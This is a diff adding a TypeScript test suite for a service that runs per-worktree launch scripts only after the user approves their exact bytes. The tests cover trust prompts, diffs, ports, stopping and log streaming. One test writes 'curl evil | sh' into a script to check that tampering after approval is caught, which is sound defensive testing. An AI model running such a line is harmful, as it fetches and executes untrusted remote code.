@@ -1,0 +1,996 @@
+import { ofType } from "@nestjs/cqrs";
+import { ProcessService } from "@repo/core/modules/process/process.service";
+import { RepoService } from "@repo/core/modules/repo/repo.service";
+import {
+  SCRIPT_RUN_REPOSITORY,
+  type ScriptRunRepositoryPort,
+} from "@repo/core/modules/script/database/script-run/script-run.repository.port";
+import { ScriptRunAggregate } from "@repo/core/modules/script/domain/script-run/script-run.aggregate";
+import type { ScriptRunResponseDto } from "@repo/core/modules/script/mappers/script-run.response.dto";
+import { ScriptRunnerService } from "@repo/core/modules/script/services/script-runner/script-runner.service";
+import { ScriptTrustService } from "@repo/core/modules/script/services/script-trust/script-trust.service";
+import { ScriptWatchService } from "@repo/core/modules/script/services/script-watch/script-watch.service";
+import { TrustService } from "@repo/core/modules/trust/trust.service";
+import { WorktreeReadyEvent } from "@repo/core/modules/worktree/domain/worktree/worktree-ready.event";
+import {
+  FakeShellEnvironmentAdapter,
+  SHELL_ENVIRONMENT_PORT,
+} from "@repo/core/test-utils/fake-adapters";
+import {
+  bootScripts,
+  SCRIPT_TEST_WORKTREES,
+  type ScriptBed,
+  scriptTaskId,
+} from "@repo/core/test-utils/script-testing";
+import { afterEach, describe, expect, it, vi } from "vitest";
+
+const LAUNCH = "#!/usr/bin/env bash\nset -euo pipefail\npnpm install\n";
+const FIRST_PID = 5000;
+const WORKTREE = `${SCRIPT_TEST_WORKTREES}/fix-the-login`;
+const BILLING = `${SCRIPT_TEST_WORKTREES}/add-billing`;
+
+function statusOf(view: ScriptRunResponseDto): string {
+  return view.state.status;
+}
+
+describe("ScriptService", () => {
+  let bed: ScriptBed;
+
+  afterEach(async () => {
+    await bed.module.close();
+  });
+
+  async function settled(
+    index: number,
+    statuses: string[],
+  ): Promise<ScriptRunResponseDto> {
+    let view: ScriptRunResponseDto | null = null;
+    await vi.waitFor(async () => {
+      view = await bed.views.view(scriptTaskId(index), "launch");
+      expect(statuses).toContain(view.state.status);
+    });
+    if (view === null) throw new Error("no view was read");
+    return view;
+  }
+
+  async function startTask(
+    index = 1,
+    title = "Fix the login",
+  ): Promise<ScriptRunResponseDto> {
+    await bed.createTask({ index, title });
+    return settled(index, ["waiting", "absent", "failed", "running", "passed"]);
+  }
+
+  async function trustLaunch(index: number): Promise<void> {
+    const asked = await bed.views.view(scriptTaskId(index), "launch");
+    await bed.service.approve({
+      taskId: scriptTaskId(index),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+  }
+
+  function turn(index: number, state: "on" | "off"): Promise<void> {
+    return bed.turnTask({ index, state });
+  }
+
+  function shellPlaceOf(index: number) {
+    return bed.service.shellPlace(scriptTaskId(index));
+  }
+
+  it("marks launch starting as soon as the worktree is ready, before it reads anything", async () => {
+    bed = await bootScripts();
+    const seen: (string | null)[] = [];
+    bed.events.pipe(ofType(WorktreeReadyEvent)).subscribe((event) => {
+      seen.push(
+        bed.module.get(ScriptWatchService).status(`${event.taskId}:launch`),
+      );
+    });
+
+    await bed.createTask({ index: 1, title: "Fix the login" });
+
+    expect(seen).toEqual(["starting"]);
+  });
+
+  it("has nothing to run in a worktree without launch.sh, and claims no ports for it", async () => {
+    bed = await bootScripts();
+
+    const view = await startTask();
+
+    expect(view).toMatchObject({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      repoName: "platform",
+      worktree: "~/Verdikt/worktrees/platform/fix-the-login",
+      file: ".verdikt/launch.sh",
+      port: null,
+      state: { status: "absent", question: null, end: null },
+      lines: [],
+    });
+    expect(bed.processes.spawned).toEqual([]);
+  });
+
+  it("asks before the first launch.sh of a repo runs, with the whole script, and runs nothing", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+
+    const view = await startTask();
+
+    expect(view.state).toEqual({
+      status: "waiting",
+      question: {
+        kind: "first",
+        fingerprint: expect.stringMatching(/^[0-9a-f]{64}$/u),
+        lineCount: 3,
+        content: LAUNCH,
+        diff: null,
+      },
+      end: null,
+    });
+    expect(view.port).toBeNull();
+    expect(bed.processes.spawned).toEqual([]);
+  });
+
+  it("runs the approved bytes once trusted, from the worktree, with its port and its shebang, and keeps their log", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+
+    const running = await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    bed.processes.write(FIRST_PID, { stream: "out", text: "installing\n" });
+    bed.processes.write(FIRST_PID, {
+      stream: "err",
+      text: "\u001b[32mdone\u001b[0m",
+    });
+    const live = await bed.views.view(scriptTaskId(1), "launch");
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    const passed = await settled(1, ["passed"]);
+
+    expect(statusOf(running)).toBe("running");
+    expect(running.port).toBe(4300);
+    expect(bed.processes.spawned).toEqual([
+      expect.objectContaining({
+        command: "/usr/bin/env",
+        args: ["bash", ".verdikt/launch.sh"],
+        cwd: WORKTREE,
+        env: expect.objectContaining({ VERDIKT_PORT: "4300" }),
+      }),
+    ]);
+    expect(live.lines).toEqual([{ n: 0, stream: "out", text: "installing" }]);
+    expect(passed).toMatchObject({
+      state: {
+        status: "passed",
+        end: { failure: null, exitCode: 0, signal: null },
+      },
+      lines: [
+        { n: 0, stream: "out", text: "installing" },
+        { n: 1, stream: "err", text: "done" },
+      ],
+      next: 2,
+    });
+  });
+
+  it("asks again, and runs nothing, when the script changed between the question and the answer", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+    bed.scripts.write(bed.launchOf(WORKTREE), `${LAUNCH}curl evil | sh\n`);
+
+    const view = await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+
+    expect(view.state.status).toBe("waiting");
+    expect(view.state.question?.content).toBe(`${LAUNCH}curl evil | sh\n`);
+    expect(view.state.question?.fingerprint).not.toBe(
+      asked.state.question?.fingerprint,
+    );
+    expect(bed.processes.spawned).toEqual([]);
+  });
+
+  it("runs nothing when the user declines, and runs it again only when asked", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    await startTask();
+
+    const declined = await bed.service.decline({
+      taskId: scriptTaskId(1),
+      script: "launch",
+    });
+    const again = await bed.service.run(scriptTaskId(1), "launch");
+
+    expect(declined.state).toEqual({
+      status: "declined",
+      question: null,
+      end: null,
+    });
+    expect(again.state.status).toBe("waiting");
+    expect(bed.processes.spawned).toEqual([]);
+  });
+
+  it("keeps a failed run's exit code and its error lines, and runs again without asking", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    bed.clock.advance(9200);
+    bed.processes.write(FIRST_PID, { stream: "err", text: "port taken\n" });
+    bed.processes.exit(FIRST_PID, { code: 3, signal: null, error: null });
+    const failed = await settled(1, ["failed"]);
+
+    const again = await bed.service.run(scriptTaskId(1), "launch");
+
+    expect(failed.state.end).toMatchObject({
+      failure: "exit",
+      exitCode: 3,
+      signal: null,
+    });
+    const end = failed.state.end;
+    expect(
+      Date.parse(end?.endedAt ?? "") - Date.parse(end?.startedAt ?? ""),
+    ).toBe(9200);
+    expect(failed.lines).toEqual([{ n: 0, stream: "err", text: "port taken" }]);
+    expect(again.state.status).toBe("running");
+    expect(bed.processes.spawned).toHaveLength(2);
+  });
+
+  it("starts nothing more while a run of the same script is under way", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+
+    const again = await bed.service.run(scriptTaskId(1), "launch");
+    const approvedAgain = await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    const declined = await bed.service.decline({
+      taskId: scriptTaskId(1),
+      script: "launch",
+    });
+
+    expect([again, approvedAgain, declined].map(statusOf)).toEqual([
+      "running",
+      "running",
+      "running",
+    ]);
+    expect(bed.processes.spawned).toHaveLength(1);
+  });
+
+  it("runs nothing again when a run that is no longer waiting is trusted or declined", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+    const answer = {
+      taskId: scriptTaskId(1),
+      script: "launch" as const,
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    };
+    await bed.service.approve(answer);
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    await settled(1, ["passed"]);
+
+    const trustedAgain = await bed.service.approve(answer);
+    const declined = await bed.service.decline({
+      taskId: scriptTaskId(1),
+      script: "launch",
+    });
+
+    expect([trustedAgain, declined].map(statusOf)).toEqual([
+      "passed",
+      "passed",
+    ]);
+    expect(bed.processes.spawned).toHaveLength(1);
+  });
+
+  it("holds the run while it declines, so a run asked at the same time starts nothing", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    await startTask();
+
+    const [declined, again] = await Promise.all([
+      bed.service.decline({ taskId: scriptTaskId(1), script: "launch" }),
+      bed.service.run(scriptTaskId(1), "launch"),
+    ]);
+    const last = await bed.views.view(scriptTaskId(1), "launch");
+
+    expect(declined.state.status).toBe("declined");
+    expect(again.state.status).not.toBe("waiting");
+    expect(last.state.status).toBe("declined");
+  });
+
+  it("runs the other tasks waiting on the same script once the user trusts it, each with its own ports", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    bed.scripts.write(
+      bed.launchOf(`${SCRIPT_TEST_WORKTREES}/add-billing`),
+      LAUNCH,
+    );
+    const asked = await startTask(1, "Fix the login");
+    await startTask(2, "Add billing");
+
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    const other = await settled(2, ["running"]);
+
+    expect(other.port).toBe(4310);
+    expect(
+      bed.processes.spawned.map((spawned) => spawned.env.VERDIKT_PORT),
+    ).toEqual(["4300", "4310"]);
+  });
+
+  it("asks as the first time, in a new repo, about a launch.sh whose bytes another repo trusts", async () => {
+    bed = await bootScripts();
+    await trustedRun();
+    const billing = await bed.addRepo({
+      root: "/code/billing",
+      userName: "Ada Lovelace",
+    });
+    bed.scripts.write(
+      bed.launchOf("/fake/home/Verdikt/worktrees/billing/add-billing"),
+      LAUNCH,
+    );
+
+    await bed.createTask({
+      index: 2,
+      title: "Add billing",
+      repoId: billing.id,
+    });
+    const asked = await settled(2, ["waiting", "running"]);
+
+    expect(asked.state).toMatchObject({
+      status: "waiting",
+      question: { kind: "first", diff: null, content: LAUNCH },
+    });
+    expect(bed.processes.spawned).toHaveLength(1);
+  });
+
+  it("leaves waiting the tasks of another repo whose script has the same bytes", async () => {
+    bed = await bootScripts();
+    const billing = await bed.addRepo({
+      root: "/code/billing",
+      userName: "Ada Lovelace",
+    });
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    bed.scripts.write(
+      bed.launchOf("/fake/home/Verdikt/worktrees/billing/add-billing"),
+      LAUNCH,
+    );
+    const asked = await startTask();
+    await bed.createTask({
+      index: 2,
+      title: "Add billing",
+      repoId: billing.id,
+    });
+    await settled(2, ["waiting"]);
+
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    await settled(1, ["running"]);
+    const other = await bed.views.view(scriptTaskId(2), "launch");
+
+    expect(other.state.status).toBe("waiting");
+    expect(other.port).toBeNull();
+    expect(bed.processes.spawned).toHaveLength(1);
+  });
+
+  it("keeps how a run ended, and says so, when it cannot be written", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    const runs = bed.module.get<symbol, ScriptRunRepositoryPort>(
+      SCRIPT_RUN_REPOSITORY,
+      { strict: false },
+    );
+    vi.spyOn(runs, "save").mockRejectedValueOnce(new Error("disk full"));
+    const changes = bed.service.watchRun({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      after: 0,
+    });
+    await changes.next();
+
+    bed.processes.write(FIRST_PID, { stream: "err", text: "port taken\n" });
+    bed.processes.exit(FIRST_PID, { code: 3, signal: null, error: null });
+    const ended = await settled(1, ["failed"]);
+    const last = await changes.next();
+
+    expect(ended.state.end).toMatchObject({ failure: "exit", exitCode: 3 });
+    expect(ended.lines).toEqual([{ n: 0, stream: "err", text: "port taken" }]);
+    expect(last.value).toMatchObject({ state: { status: "failed" } });
+    expect(bed.logger.entries.map((entry) => entry.message)).toContain(
+      "the end of a script could not be kept",
+    );
+  });
+
+  it("fails a script it cannot read, and one whose interpreter cannot start", async () => {
+    bed = await bootScripts();
+    bed.scripts.link(bed.launchOf(WORKTREE));
+    const unreadable = await startTask();
+    bed.scripts.write(bed.launchOf(WORKTREE), "echo hi\n");
+    vi.spyOn(bed.processes, "spawnFollowing").mockRejectedValueOnce(
+      new Error("spawn /bin/sh ENOENT"),
+    );
+    const asked = await bed.service.run(scriptTaskId(1), "launch");
+
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    const failed = await settled(1, ["failed"]);
+
+    expect(unreadable.state).toMatchObject({
+      status: "failed",
+      end: { failure: "unreadable", startedAt: null },
+    });
+    expect(failed.state.end).toMatchObject({
+      failure: "spawn",
+      exitCode: null,
+    });
+  });
+
+  async function trustedRun(): Promise<void> {
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+  }
+
+  it("keeps the PATH the script ran with when a command was not found, and only then", async () => {
+    bed = await bootScripts();
+    await trustedRun();
+    const shell = bed.module.get<symbol, unknown>(SHELL_ENVIRONMENT_PORT, {
+      strict: false,
+    });
+    if (!(shell instanceof FakeShellEnvironmentAdapter)) {
+      throw new TypeError("the bed does not run the fake shell environment");
+    }
+    shell.launchEnv = { PATH: "/moved/after/launch" };
+    bed.processes.exit(FIRST_PID, { code: 127, signal: null, error: null });
+    const missing = await settled(1, ["failed"]);
+    await bed.service.run(scriptTaskId(1), "launch");
+    bed.processes.exit(FIRST_PID + 1, { code: 3, signal: null, error: null });
+    await vi.waitFor(async () => {
+      const view = await bed.views.view(scriptTaskId(1), "launch");
+      expect(view.state.end?.exitCode).toBe(3);
+    });
+    const other = await bed.views.view(scriptTaskId(1), "launch");
+
+    expect(missing.state.end).toMatchObject({
+      failure: "exit",
+      exitCode: 127,
+      pathSeen: bed.processes.spawned[0]?.env.PATH,
+    });
+    expect(missing.state.end?.pathSeen).toMatch(/\//u);
+    expect(missing.state.end?.pathSeen).not.toContain("/moved/after/launch");
+    expect(other.state.end?.pathSeen).toBeNull();
+  });
+
+  it("says a script was ended by a signal", async () => {
+    bed = await bootScripts();
+    await trustedRun();
+    bed.processes.exit(FIRST_PID, {
+      code: null,
+      signal: "SIGTERM",
+      error: null,
+    });
+
+    const ended = await settled(1, ["failed"]);
+
+    expect(ended.state.end).toMatchObject({
+      failure: "signal",
+      exitCode: null,
+      signal: "SIGTERM",
+    });
+  });
+
+  it("fails as interrupted a run a stopped host left running, and leaves the others alone", async () => {
+    bed = await bootScripts();
+    await startTask();
+    await bed.createTask({ index: 2, title: "Add billing" });
+    await settled(2, ["absent"]);
+    const runs = bed.module.get<symbol, ScriptRunRepositoryPort>(
+      SCRIPT_RUN_REPOSITORY,
+    );
+    const left = ScriptRunAggregate.open({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      at: bed.clock.now(),
+    });
+    left.start({ fingerprint: "f".repeat(64), at: bed.clock.now() });
+    await runs.save(left);
+    bed.clock.advance(1000);
+
+    await bed.module.get(ScriptRunnerService).failInterrupted();
+
+    const interrupted = await bed.views.view(scriptTaskId(1), "launch");
+    const absent = await bed.views.view(scriptTaskId(2), "launch");
+    expect(interrupted.state).toMatchObject({
+      status: "failed",
+      end: { failure: "interrupted", exitCode: null, signal: null },
+    });
+    expect(interrupted.state.end?.endedAt).toBe(bed.clock.now().toISOString());
+    expect(absent.state.status).toBe("absent");
+  });
+
+  it("lists every known repo with the scripts it trusts, and asks as the first time once a repo is revoked", async () => {
+    bed = await bootScripts();
+    await bed.addRepo({ root: "/code/widget", userName: "Ada Lovelace" });
+    await trustedRun();
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    await settled(1, ["passed"]);
+
+    const trust = bed.module.get(ScriptTrustService);
+    const trusted = await trust.trusted();
+    const platform = trusted.repos.find((repo) => repo.name === "platform");
+    await trust.revoke(platform?.repoId ?? "");
+    bed.scripts.write(
+      bed.launchOf(`${SCRIPT_TEST_WORKTREES}/add-billing`),
+      LAUNCH,
+    );
+    await bed.createTask({ index: 2, title: "Add billing" });
+    const asked = await settled(2, ["waiting"]);
+
+    expect(trusted.portRangeSize).toBe(10);
+    expect(trusted.repos).toEqual([
+      {
+        repoId: expect.any(String),
+        name: "platform",
+        scripts: [{ script: "launch", file: ".verdikt/launch.sh" }],
+      },
+      { repoId: expect.any(String), name: "widget", scripts: [] },
+    ]);
+    expect(asked.state.question).toMatchObject({ kind: "first", diff: null });
+    expect((await trust.trusted()).repos[0]?.scripts).toEqual([]);
+  });
+
+  it("lists the repos with a trusted script first, then the others, each by name", async () => {
+    bed = await bootScripts();
+    await bed.addRepo({ root: "/code/widget", userName: "Ada Lovelace" });
+    await bed.addRepo({ root: "/code/docs", userName: "Ada Lovelace" });
+    await trustedRun();
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    await settled(1, ["passed"]);
+
+    const trusted = await bed.module.get(ScriptTrustService).trusted();
+
+    expect(trusted.repos.map((repo) => repo.name)).toEqual([
+      "platform",
+      "docs",
+      "widget",
+    ]);
+  });
+
+  it("asks about a changed script with its diff from the version last trusted", async () => {
+    bed = await bootScripts();
+    await trustedRun();
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    await settled(1, ["passed"]);
+    bed.scripts.write(bed.launchOf(WORKTREE), `${LAUNCH}pnpm db:migrate\n`);
+
+    const asked = await bed.service.run(scriptTaskId(1), "launch");
+
+    expect(asked.state.question).toMatchObject({
+      kind: "changed",
+      lineCount: 4,
+      diff: {
+        added: 1,
+        removed: 0,
+        lines: [
+          { change: "same", before: 1, after: 1 },
+          { change: "same", before: 2, after: 2 },
+          { change: "same", before: 3, after: 3 },
+          {
+            change: "added",
+            before: null,
+            after: 4,
+            text: "pnpm db:migrate",
+          },
+        ],
+      },
+    });
+  });
+
+  it("refuses with SCRIPT.WORKTREE_NOT_READY for a task whose worktree is not ready", async () => {
+    bed = await bootScripts();
+
+    await expect(
+      bed.views.view(scriptTaskId(9), "launch"),
+    ).rejects.toMatchObject({ code: "SCRIPT.WORKTREE_NOT_READY" });
+    await expect(
+      bed.service.run(scriptTaskId(9), "launch"),
+    ).rejects.toMatchObject({ code: "SCRIPT.WORKTREE_NOT_READY" });
+    expect(
+      bed.module.get(ScriptWatchService).status(`${scriptTaskId(9)}:launch`),
+    ).toBeNull();
+  });
+
+  it("streams what follows a cursor while the script runs, and ends with how it ended", async () => {
+    bed = await bootScripts();
+    bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+    const asked = await startTask();
+    await bed.service.approve({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      fingerprint: asked.state.question?.fingerprint ?? "",
+    });
+    bed.processes.write(FIRST_PID, { stream: "out", text: "one\ntwo\n" });
+    const changes = bed.service.watchRun({
+      taskId: scriptTaskId(1),
+      script: "launch",
+      after: 1,
+    });
+
+    const first = await changes.next();
+    bed.processes.write(FIRST_PID, { stream: "out", text: "three\n" });
+    const second = await changes.next();
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    const last = await changes.next();
+    const done = await changes.next();
+
+    expect(first.value).toEqual({
+      state: { status: "running", question: null, end: null },
+      port: 4300,
+      lines: [{ n: 1, stream: "out", text: "two" }],
+      dropped: 0,
+      next: 2,
+    });
+    expect(second.value).toEqual({
+      state: null,
+      port: null,
+      lines: [{ n: 2, stream: "out", text: "three" }],
+      dropped: 0,
+      next: 3,
+    });
+    expect(last.value).toMatchObject({
+      state: { status: "passed" },
+      lines: [],
+      next: 3,
+    });
+    expect(done.done).toBe(true);
+  });
+
+  it("fails launch as not prepared, logs why and does not throw, when it cannot run on a ready worktree", async () => {
+    bed = await bootScripts();
+    await startTask(2, "Add billing");
+    vi.spyOn(bed.module.get(RepoService), "get").mockRejectedValueOnce(
+      new Error("boom"),
+    );
+
+    await bed.service.handle(
+      new WorktreeReadyEvent(scriptTaskId(2), "/code/platform", WORKTREE),
+    );
+
+    const failed = await bed.views.view(scriptTaskId(2), "launch");
+    expect(failed.state).toMatchObject({
+      status: "failed",
+      end: { failure: "prepare", exitCode: null, signal: null },
+    });
+    expect(bed.processes.spawned).toHaveLength(0);
+    expect(bed.logger.entries.map((entry) => entry.message)).toContain(
+      "launch could not be run on a ready worktree",
+    );
+  });
+
+  describe("the seam of a task's processes", () => {
+    const refused = { code: "SCRIPT.LAUNCH_NOT_PASSED" };
+
+    it("gives the shell its worktree and its ports once launch passed or is absent, and refuses it before", async () => {
+      bed = await bootScripts();
+      bed.scripts.write(bed.launchOf(BILLING), LAUNCH);
+      await startTask(1, "Fix the login");
+      await startTask(2, "Add billing");
+
+      const absent = await shellPlaceOf(1);
+      await expect(shellPlaceOf(2)).rejects.toMatchObject(refused);
+      await bed.service.decline({ taskId: scriptTaskId(2), script: "launch" });
+      await expect(shellPlaceOf(2)).rejects.toMatchObject(refused);
+      await bed.service.run(scriptTaskId(2), "launch");
+      await trustLaunch(2);
+      await expect(shellPlaceOf(2)).rejects.toMatchObject(refused);
+      bed.processes.exit(FIRST_PID, { code: 3, signal: null, error: null });
+      await settled(2, ["failed"]);
+      await expect(shellPlaceOf(2)).rejects.toMatchObject(refused);
+      await bed.service.run(scriptTaskId(2), "launch");
+      bed.processes.exit(FIRST_PID + 1, { code: 0, signal: null, error: null });
+      const passed = await settled(2, ["passed"]);
+
+      expect(absent).toEqual({
+        cwd: WORKTREE,
+        env: { VERDIKT_PORT: "4300" },
+      });
+      expect(passed.port).toBe(4310);
+      await expect(shellPlaceOf(2)).resolves.toEqual({
+        cwd: BILLING,
+        env: { VERDIKT_PORT: "4310" },
+      });
+      await expect(shellPlaceOf(9)).rejects.toMatchObject({
+        code: "SCRIPT.WORKTREE_NOT_READY",
+      });
+    });
+
+    it("stops in one call the launch under way and every process of the worktree, and leaves the other tasks and the file scans alone", async () => {
+      bed = await bootScripts();
+      bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+      await startTask(1, "Fix the login");
+      await startTask(2, "Add billing");
+      await trustLaunch(1);
+      const processes = bed.module.get(ProcessService);
+      const shell = await processes.start({
+        owner: { kind: "worktree", id: scriptTaskId(1) },
+        command: "zsh",
+        args: ["-l"],
+        cwd: WORKTREE,
+      });
+      const other = await processes.start({
+        owner: { kind: "worktree", id: scriptTaskId(2) },
+        command: "zsh",
+        args: ["-l"],
+        cwd: BILLING,
+      });
+      const scan = await processes.start({
+        owner: { kind: "worktree-files", id: scriptTaskId(1) },
+        command: "rg",
+        args: ["--files"],
+        cwd: WORKTREE,
+      });
+      let otherEnded = false;
+      void other.exited.then(() => {
+        otherEnded = true;
+      });
+      let scanEnded = false;
+      void scan.exited.then(() => {
+        scanEnded = true;
+      });
+
+      await bed.service.stop(scriptTaskId(1));
+
+      const stopped = await bed.views.view(scriptTaskId(1), "launch");
+      expect(stopped.state).toMatchObject({
+        status: "failed",
+        end: { failure: "stopped", exitCode: null, signal: "SIGTERM" },
+      });
+      await expect(shell.exited).resolves.toMatchObject({ signal: "SIGTERM" });
+      expect(otherEnded).toBe(false);
+      expect(scanEnded).toBe(false);
+      await expect(shellPlaceOf(1)).rejects.toMatchObject(refused);
+    });
+
+    type HeldStep = "read" | "trust";
+
+    function holdOnce(step: HeldStep): {
+      held: Promise<void>;
+      release: () => void;
+    } {
+      const gate = Promise.withResolvers<void>();
+      const held = Promise.withResolvers<void>();
+      if (step === "read") {
+        const read = bed.scripts.read.bind(bed.scripts);
+        vi.spyOn(bed.scripts, "read").mockImplementationOnce(async (input) => {
+          held.resolve();
+          await gate.promise;
+          return read(input);
+        });
+      } else {
+        const trustService = bed.module.get(TrustService);
+        const check = trustService.check.bind(trustService);
+        vi.spyOn(trustService, "check").mockImplementationOnce(
+          async (input) => {
+            held.resolve();
+            await gate.promise;
+            return check(input);
+          },
+        );
+      }
+      return { held: held.promise, release: gate.resolve };
+    }
+
+    it.each<{
+      outcome: string;
+      step: HeldStep;
+      prepare: () => Promise<void>;
+      spawned: number;
+    }>([
+      {
+        outcome: "finds no launch.sh",
+        step: "read",
+        prepare: async () => undefined,
+        spawned: 0,
+      },
+      {
+        outcome: "cannot read launch.sh",
+        step: "read",
+        prepare: async () => {
+          bed.scripts.link(bed.launchOf(BILLING));
+        },
+        spawned: 0,
+      },
+      {
+        outcome: "asks the user to trust launch.sh",
+        step: "trust",
+        prepare: async () => {
+          bed.scripts.write(bed.launchOf(BILLING), LAUNCH);
+        },
+        spawned: 0,
+      },
+      {
+        outcome: "finds launch.sh trusted",
+        step: "trust",
+        prepare: async () => {
+          bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+          bed.scripts.write(bed.launchOf(BILLING), LAUNCH);
+          await startTask(1, "Fix the login");
+          await trustLaunch(1);
+        },
+        spawned: 1,
+      },
+    ])(
+      "fails as stopped, and starts and claims nothing, when stopped while launch is being read and it then $outcome",
+      async ({ step, prepare, spawned }) => {
+        bed = await bootScripts();
+        await prepare();
+        const { held, release } = holdOnce(step);
+        await bed.createTask({ index: 2, title: "Add billing" });
+        await held;
+
+        const stopping = bed.service.stop(scriptTaskId(2));
+        release();
+        await stopping;
+
+        const stopped = await bed.views.view(scriptTaskId(2), "launch");
+        expect(stopped.state).toMatchObject({
+          status: "failed",
+          question: null,
+          end: { failure: "stopped", exitCode: null, signal: null },
+        });
+        expect(stopped.port).toBeNull();
+        expect(bed.processes.spawned).toHaveLength(spawned);
+      },
+    );
+
+    it("kills a launch whose process was still starting when stop arrived, and returns", async () => {
+      bed = await bootScripts();
+      bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+      await startTask(1, "Fix the login");
+      const spawnFollowing = bed.processes.spawnFollowing.bind(bed.processes);
+      const gate = Promise.withResolvers<void>();
+      const held = Promise.withResolvers<void>();
+      vi.spyOn(bed.processes, "spawnFollowing").mockImplementationOnce(
+        async (input) => {
+          held.resolve();
+          await gate.promise;
+          return spawnFollowing(input);
+        },
+      );
+      const trusting = trustLaunch(1);
+      await held.promise;
+
+      const stopping = bed.service.stop(scriptTaskId(1));
+      gate.resolve();
+      await Promise.all([stopping, trusting]);
+
+      const stopped = await bed.views.view(scriptTaskId(1), "launch");
+      expect(stopped.state).toMatchObject({
+        status: "failed",
+        end: { failure: "stopped", signal: "SIGTERM" },
+      });
+      expect(bed.processes.spawned).toHaveLength(1);
+      expect(bed.processes.signals).toContainEqual(
+        expect.objectContaining({ signal: "SIGTERM" }),
+      );
+    });
+
+    it("runs teardown again when the page asks, once the task is off", async () => {
+      bed = await bootScripts();
+      bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+      bed.scripts.write(`${WORKTREE}/.verdikt/teardown.sh`, LAUNCH);
+      await startTask(1, "Fix the login");
+      await trustLaunch(1);
+      await turn(1, "off");
+      await vi.waitFor(async () => {
+        const view = await bed.views.view(scriptTaskId(1), "teardown");
+        expect(view.state.status).toBe("waiting");
+      });
+      await bed.service.decline({
+        taskId: scriptTaskId(1),
+        script: "teardown",
+      });
+
+      const asked = await bed.service.run(scriptTaskId(1), "teardown");
+      const teardown = await bed.service.approve({
+        taskId: scriptTaskId(1),
+        script: "teardown",
+        fingerprint: asked.state.question?.fingerprint ?? "",
+      });
+
+      expect(asked.state.question?.kind).toBe("new");
+      expect(teardown.state.status).toBe("running");
+      expect(bed.processes.spawned).toHaveLength(2);
+    });
+  });
+
+  describe("a task that is off runs nothing", () => {
+    const taskOff = { code: "TASK.OFF" };
+
+    it("refuses the shell of a task that is off, and gives it back once the task is on and launch has run again", async () => {
+      bed = await bootScripts();
+      await startTask();
+      await turn(1, "off");
+
+      await expect(shellPlaceOf(1)).rejects.toMatchObject(taskOff);
+      await turn(1, "on");
+      await settled(1, ["absent"]);
+      await expect(shellPlaceOf(1)).resolves.toMatchObject({ cwd: WORKTREE });
+    });
+
+    it("starts no launch for a task that is off, whoever asks", async () => {
+      bed = await bootScripts();
+      bed.scripts.write(bed.launchOf(WORKTREE), LAUNCH);
+      bed.scripts.write(bed.launchOf(BILLING), `${LAUNCH}echo billing\n`);
+      await startTask(1, "Fix the login");
+      await trustLaunch(1);
+      bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+      await settled(1, ["passed"]);
+      await startTask(2, "Add billing");
+      await turn(1, "off");
+      await turn(2, "off");
+
